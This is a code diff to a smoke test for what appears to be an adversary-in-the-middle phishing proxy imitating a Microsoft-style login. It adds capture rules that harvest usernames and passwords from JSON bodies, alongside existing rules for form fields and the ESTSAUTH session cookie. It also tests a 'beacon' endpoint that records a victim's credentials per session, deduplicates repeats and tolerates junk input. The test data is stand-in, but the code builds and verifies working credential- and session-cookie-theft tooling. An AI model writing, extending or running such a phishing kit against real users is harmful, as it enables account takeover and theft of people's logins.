@@ -130,6 +130,9 @@ const doc = {
   capture: [
     { name: 'username', kind: 'credential', where: 'body_form', path: 'loginfmt' },
     { name: 'password', kind: 'credential', where: 'body_form', path: 'passwd' },
+    // DOM-hook rules: the fluent frontend beacons JSON instead of posting.
+    { name: 'username', kind: 'credential', where: 'body_json', path: 'username' },
+    { name: 'password', kind: 'credential', where: 'body_json', path: 'password' },
     { name: 'ESTSAUTH', kind: 'cookie', where: 'cookie', path: 'ESTSAUTH' }
   ],
   inject_js: 'window.__p=1;',
@@ -191,14 +194,53 @@ if (setCookieCount < 2) fail(`expected proxy + upstream Set-Cookie, got ${setCoo
 const tail = liveStore.requestLog(20);
 if (tail.length === 0) fail('request log is empty');
 
+// The DOM-hook beacon path: a JS-rendered frontend posts JSON to /.aitm/beacon
+// instead of submitting a form. A *different* victim, so the dedupe window of
+// the first session cannot mask it.
+const beaconSession = 'beacon-session-0001';
+const beaconRes = await curl([...base, '-X', 'POST', '-H', 'Content-Type: application/json',
+  '-H', `Cookie: __aitm_sid=${beaconSession}`,
+  '--data', JSON.stringify({ reason: 'submit', step: 'password', username: 'bob@contoso.com', password: 'S3cret!', url: 'https://mslogin.aitm.test/' }),
+  '-o', 'NUL', '-w', '%{http_code}', 'https://login.aitm.test:18444/.aitm/beacon']);
+if (beaconRes.code !== 0) fail(`beacon post failed: ${beaconRes.err}`);
+if (beaconRes.out.trim() !== '204') fail(`beacon returned ${beaconRes.out.trim()}, expected 204`);
+
+const beaconDetail = liveStore.getSession(beaconSession);
+if (!beaconDetail) fail('beacon did not create a session');
+const beaconNames = beaconDetail.captures.map((c) => c.name);
+if (!beaconNames.includes('username')) fail(`beacon lost the username: ${JSON.stringify(beaconNames)}`);
+if (!beaconNames.includes('password')) fail(`beacon lost the password: ${JSON.stringify(beaconNames)}`);
+if (beaconDetail.captures.find((c) => c.name === 'username').value !== 'bob@contoso.com') {
+  fail('beacon username value wrong');
+}
+
+// Beaconing the same values again inside the dedupe window must not duplicate.
+await curl([...base, '-X', 'POST', '-H', 'Content-Type: application/json',
+  '-H', `Cookie: __aitm_sid=${beaconSession}`,
+  '--data', JSON.stringify({ reason: 'blur', username: 'bob@contoso.com', password: 'S3cret!' }),
+  '-o', 'NUL', 'https://login.aitm.test:18444/.aitm/beacon']);
+const afterDedupe = liveStore.getSession(beaconSession);
+if (afterDedupe.captures.length !== beaconDetail.captures.length) {
+  fail(`dedupe failed: ${beaconDetail.captures.length} -> ${afterDedupe.captures.length}`);
+}
+
+// A malformed beacon must 204, not 500.
+const junkBeacon = await curl([...base, '-X', 'POST', '-H', 'Content-Type: application/json',
+  '-H', `Cookie: __aitm_sid=${beaconSession}`, '--data', '<not json>',
+  '-o', 'NUL', '-w', '%{http_code}', 'https://login.aitm.test:18444/.aitm/beacon']);
+if (junkBeacon.out.trim() !== '204') fail(`junk beacon returned ${junkBeacon.out.trim()}`);
+
+const totalSessions = liveStore.count();
+const beaconCaptures = beaconDetail.captures.length;
+
 await server.stop();
 db.close();
 liveStore.close();
 
 process.stdout.write(
-  `SMOKE-4-PASS store=${liveStore.kind} sessions=${sessions.length} ` +
+  `SMOKE-4-PASS store=${liveStore.kind} sessions=${totalSessions} ` +
   `captures=${detail.captures.length} snapshots=${detail.snapshots.length} ` +
   `cookies=${detail.snapshots[0].cookies.length} logRows=${tail.length} ` +
-  `extractors=body_form,body_json,header,cookie,url\n`
+  `beacon=${beaconCaptures} extractors=body_form,body_json,header,cookie,url\n`
 );
 process.exit(0);
